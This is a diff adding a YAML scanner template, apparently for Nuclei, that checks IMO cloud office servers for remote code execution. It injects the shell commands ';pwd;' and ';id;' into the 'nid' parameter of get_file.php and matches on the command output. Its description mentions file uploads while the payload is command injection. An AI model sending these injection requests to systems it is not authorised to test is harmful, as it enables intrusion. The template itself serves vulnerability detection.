@@ -1,0 +1,52 @@
+id: imo-rce
+name: IMO - Remote Code Execution
+author: ritikchaddha
+severity: critical
+description: The lax filtering of imo cloud office/file/NDisk/get_file.php allows unlimited file uploads. Attackers can directly obtain website permissions through this vulnerability.
+tags:
+- imo
+- rce
+- vuln
+- nuclei
+references:
+- https://www.henry4e36.top/index.php/archives/130.html#cl-1
+- https://forum.butian.net/article/213
+info:
+  cwe-id: CWE-78
+  cvss-score: 9.8
+  cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+  imported-from: nuclei
+  limitations: Every step is sent even when an earlier one did not match; it is reported only when all of them did.
+requests:
+- raw:
+  - 'GET / HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  redirects: true
+  max-redirects: 2
+- raw:
+  - 'GET /file/NDisk/get_file.php?cid=1&nid=;pwd; HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  - 'GET /file/NDisk/get_file.php?cid=1&nid=;id; HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: dsl
+    dsl:
+    - (regex("home/www/html/[^\"]*/file/NDisk", body_2) && regex("uid=[0-9]+.*gid=[0-9]+.*", body_3))
+  - type: dsl
+    condition: and
+    dsl:
+    - contains(to_lower(body_1), "imo")
